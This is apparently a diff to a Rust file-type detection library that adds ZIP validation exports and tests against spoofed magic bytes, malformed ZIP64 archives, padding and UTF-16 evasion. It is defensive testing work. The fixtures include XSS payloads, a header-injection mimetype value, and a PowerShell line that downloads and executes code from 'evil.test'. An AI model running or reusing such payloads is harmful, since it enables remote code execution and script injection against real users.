@@ -11,7 +11,10 @@ use thiserror::Error;
 pub use digests::{
     compute_digests, compute_entropy, compute_entropy_profile, dotdump_preview, FileDigests,
 };
-pub use magic::{identify_binary, TypeMatch};
+pub use magic::{
+    identify_binary, open_zip_validated, validate_zip_bytes, TypeMatch,
+    MAX_ZIP64_EXTENSIBLE_DATA_SIZE, MAX_ZIP_CENTRAL_DIRECTORY_SIZE,
+};
 pub use ssdeep::{compute_ssdeep, ssdeep_compare};
 pub use text::{identify_text, is_likely_text};
 
@@ -233,7 +236,13 @@ mod tests {
         assert_eq!(identify_bytes(rar).file_type, "archive/rar");
 
         let mut tar = vec![0u8; 512];
+        tar[0..8].copy_from_slice(b"test.txt");
         tar[257..262].copy_from_slice(b"ustar");
+        tar[262] = 0;
+        tar[148..156].fill(b' ');
+        let chk: u32 = tar[..512].iter().map(|&b| u32::from(b)).sum();
+        let chk_str = format!("{chk:06o}\0 ");
+        tar[148..156].copy_from_slice(chk_str.as_bytes());
         assert_eq!(identify_bytes(&tar).file_type, "archive/tar");
 
         let png = [0x89, b'P', b'N', b'G', 0x0D, 0x0A, 0x1A, 0x0A, 0x00, 0x00];
@@ -308,5 +317,190 @@ mod tests {
         assert_eq!(r.ascii.len(), 64);
         assert_eq!(r.hex.len(), 128);
         assert_eq!(r.size, 4096);
+    }
+
+    #[test]
+    fn rejects_spoofed_pdf_and_tar_magic() {
+        // Embedded %PDF- inside HTML comment or script must NOT be classified as PDF
+        let spoofed_html = b"<!-- %PDF-1.7 --><html><script>alert(1)</script></html>";
+        assert_eq!(identify_bytes(spoofed_html).file_type, "code/html");
+
+        let spoofed_py = b"#!/usr/bin/env python3\n# %PDF-1.7\nimport os\n";
+        assert_eq!(identify_bytes(spoofed_py).file_type, "code/python");
+
+        // Leading UTF-8 BOM + ASCII whitespace before %PDF- IS valid PDF
+        let bom_pdf = b"\xEF\xBB\xBF  \r\n%PDF-1.7\n%%EOF";
+        assert_eq!(identify_bytes(bom_pdf).file_type, "document/pdf");
+
+        // Spoofed 'ustar' at offset 257 inside HTML without valid TAR checksum must NOT be archive/tar
+        let mut spoofed_tar_html = b"<html><body>".to_vec();
+        spoofed_tar_html.resize(257, b' ');
+        spoofed_tar_html.extend_from_slice(b"ustar\0");
+        spoofed_tar_html.resize(512, b' ');
+        spoofed_tar_html.extend_from_slice(b"<script>alert(1)</script></body></html>");
+        assert_eq!(identify_bytes(&spoofed_tar_html).file_type, "code/html");
+
+        // Spoofed 'ustar' at offset 257 inside a PNG must remain image/png
+        let mut png_ustar = vec![0x89, b'P', b'N', b'G', 0x0D, 0x0A, 0x1A, 0x0A];
+        png_ustar.resize(512, 0);
+        png_ustar[257..262].copy_from_slice(b"ustar");
+        assert_eq!(identify_bytes(&png_ustar).file_type, "image/png");
+    }
+
+    #[test]
+    fn zip_validation_blocks_multi_eocd_and_malformed_zip64() {
+        let valid = make_zip(&[("a.txt", b"hello")]);
+        assert!(validate_zip_bytes(&valid).is_ok());
+        assert!(open_zip_validated(&valid).is_ok());
+
+        // Appending a second PK\x05\x06 EOCD signature triggers anti-backtracking rejection
+        let mut multi_eocd = valid.clone();
+        multi_eocd.extend_from_slice(b"PK\x05\x06");
+        multi_eocd.extend_from_slice(&[0u8; 18]);
+        assert!(validate_zip_bytes(&multi_eocd).is_err());
+        assert!(open_zip_validated(&multi_eocd).is_err());
+
+        // Truncated ZIP64 locator (sentinel values in EOCD without locator) is rejected
+        let mut bad_z64 = vec![0u8; 22];
+        bad_z64[0..4].copy_from_slice(b"PK\x05\x06");
+        bad_z64[12..16].copy_from_slice(&u32::MAX.to_le_bytes());
+        bad_z64[16..20].copy_from_slice(&u32::MAX.to_le_bytes());
+        assert!(validate_zip_bytes(&bad_z64).is_err());
+
+        // Oversized ZIP64 extensible data (> 64 KiB) is rejected before ZipArchive::new
+        let ext_len = (MAX_ZIP64_EXTENSIBLE_DATA_SIZE as usize) + 16;
+        let eocd64_size = 44u64 + (ext_len as u64);
+        let mut big_ext = Vec::with_capacity(56 + ext_len + 20 + 22);
+        big_ext.extend_from_slice(b"PK\x06\x06");
+        big_ext.extend_from_slice(&eocd64_size.to_le_bytes());
+        big_ext.extend_from_slice(&[0u8; 44]); // fixed fields (all 0)
+        big_ext.extend(std::iter::repeat_n(0u8, ext_len));
+        // ZIP64 EOCD locator at offset 56 + ext_len pointing to EOCD64 at offset 0
+        big_ext.extend_from_slice(b"PK\x06\x07");
+        big_ext.extend_from_slice(&0u32.to_le_bytes()); // disk with CD
+        big_ext.extend_from_slice(&0u64.to_le_bytes()); // EOCD64 offset = 0
+        big_ext.extend_from_slice(&1u32.to_le_bytes()); // total disks = 1
+                                                        // ZIP32 EOCD with ZIP64 sentinels
+        big_ext.extend_from_slice(b"PK\x05\x06");
+        big_ext.extend_from_slice(&0u16.to_le_bytes());
+        big_ext.extend_from_slice(&0u16.to_le_bytes());
+        big_ext.extend_from_slice(&u16::MAX.to_le_bytes());
+        big_ext.extend_from_slice(&u16::MAX.to_le_bytes());
+        big_ext.extend_from_slice(&u32::MAX.to_le_bytes());
+        big_ext.extend_from_slice(&u32::MAX.to_le_bytes());
+        big_ext.extend_from_slice(&0u16.to_le_bytes());
+        assert!(validate_zip_bytes(&big_ext).is_err());
+    }
+
+    #[test]
+    fn zip_classification_normalizes_paths_handles_many_entries_and_sanitizes_odf_mime() {
+        // Case-variant & './'-prefixed OOXML disguised with AndroidManifest.xml -> document/office/word
+        let disguised_ooxml = make_zip(&[
+            ("AndroidManifest.xml", b"decoy"),
+            ("./[Content_Types].xml", b"<Types/>"),
+            ("./Word/Document.xml", b"<w:document/>"),
+        ]);
+        assert_eq!(
+            identify_bytes(&disguised_ooxml).file_type,
+            "document/office/word"
+        );
+
+        // ODF mimetype takes precedence over APK/JAR markers and emits canonical MIME constant
+        let odt_with_decoy = make_zip(&[
+            ("mimetype", b"application/vnd.oasis.opendocument.text"),
+            ("AndroidManifest.xml", b"decoy"),
+            ("META-INF/MANIFEST.MF", b"Manifest-Version: 1.0\n"),
+        ]);
+        let r_odt = identify_bytes(&odt_with_decoy);
+        assert_eq!(r_odt.file_type, "document/odt/text");
+        assert_eq!(r_odt.mime, "application/vnd.oasis.opendocument.text");
+
+        // Spoofed/header-injection mimetype must NOT be reflected into IdentifyResult.mime
+        let spoofed_mime = make_zip(&[(
+            "mimetype",
+            b"text/html; opendocument.text\r\nX-Injected: evil",
+        )]);
+        let r_spoof = identify_bytes(&spoofed_mime);
+        assert_eq!(r_spoof.file_type, "archive/zip");
+        assert_eq!(r_spoof.mime, "application/zip");
+        assert!(!r_spoof.mime.contains('\r'));
+        assert!(!r_spoof.mime.contains("text/html"));
+
+        // OOXML markers placed after >4096 dummy entries are still detected
+        let mut entries: Vec<(String, Vec<u8>)> = (0..4105)
+            .map(|i| (format!("pad/{i:05}.txt"), Vec::new()))
+            .collect();
+        entries.push(("[Content_Types].xml".to_string(), b"<Types/>".to_vec()));
+        entries.push(("word/document.xml".to_string(), b"<w:document/>".to_vec()));
+        let refs: Vec<(&str, &[u8])> = entries
+            .iter()
+            .map(|(k, v)| (k.as_str(), v.as_slice()))
+            .collect();
+        let big_docx = make_zip(&refs);
+        assert_eq!(identify_bytes(&big_docx).file_type, "document/office/word");
+    }
+
+    #[test]
+    fn identifies_svg_padded_html_and_utf16_payloads() {
+        // SVG classification (root <svg>, with XML prolog + embedded <script>, and .svg tiebreaker)
+        let svg_direct = b"<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(1)\"></svg>";
+        let r_svg = identify_bytes(svg_direct);
+        assert_eq!(r_svg.file_type, "image/svg");
+        assert_eq!(r_svg.mime, "image/svg+xml");
+
+        let svg_xml = b"<?xml version=\"1.0\"?><svg><script>alert(1)</script></svg>";
+        assert_eq!(identify_bytes(svg_xml).file_type, "image/svg");
+
+        let svg_hint = identify_bytes_with_name(b"plain", Some("diagram.svg"));
+        assert_eq!(svg_hint.file_type, "image/svg");
+        assert_eq!(svg_hint.mime, "image/svg+xml");
+
+        // HTML padded beyond 64 KiB with whitespace or comments is still classified as code/html
+        let mut padded_html = vec![b' '; 70_000];
+        padded_html.extend_from_slice(b"<html><body><script>alert(1)</script></body></html>");
+        assert_eq!(identify_bytes(&padded_html).file_type, "code/html");
+
+        let mut comment_padded = b"<!-- ".to_vec();
+        comment_padded.extend(std::iter::repeat_n(b'A', 70_000));
+        comment_padded.extend_from_slice(b" --><svg onload=alert(1)></svg>");
+        assert_eq!(identify_bytes(&comment_padded).file_type, "image/svg");
+
+        // UTF-16LE with BOM: HTML, SVG, and PowerShell
+        let encode_utf16le = |s: &str, bom: bool| -> Vec<u8> {
+            let mut out = Vec::new();
+            if bom {
+                out.extend_from_slice(&[0xFF, 0xFE]);
+            }
+            for u in s.encode_utf16() {
+                out.extend_from_slice(&u.to_le_bytes());
+            }
+            out
+        };
+        let encode_utf16be = |s: &str, bom: bool| -> Vec<u8> {
+            let mut out = Vec::new();
+            if bom {
+                out.extend_from_slice(&[0xFE, 0xFF]);
+            }
+            for u in s.encode_utf16() {
+                out.extend_from_slice(&u.to_be_bytes());
+            }
+            out
+        };
+
+        let u16_svg = encode_utf16le("<svg onload=\"alert(1)\"></svg>", true);
+        assert!(is_likely_text(&u16_svg));
+        assert_eq!(identify_bytes(&u16_svg).file_type, "image/svg");
+
+        let u16_ps = encode_utf16le(
+            "$wc = New-Object System.Net.WebClient\nInvoke-Expression ($wc.DownloadString('http://evil.test'))",
+            false,
+        );
+        assert!(is_likely_text(&u16_ps));
+        assert_eq!(identify_bytes(&u16_ps).file_type, "code/powershell");
+
+        let u16be_html =
+            encode_utf16be("<html><body><script>alert(1)</script></body></html>", true);
+        assert!(is_likely_text(&u16be_html));
+        assert_eq!(identify_bytes(&u16be_html).file_type, "code/html");
     }
 }
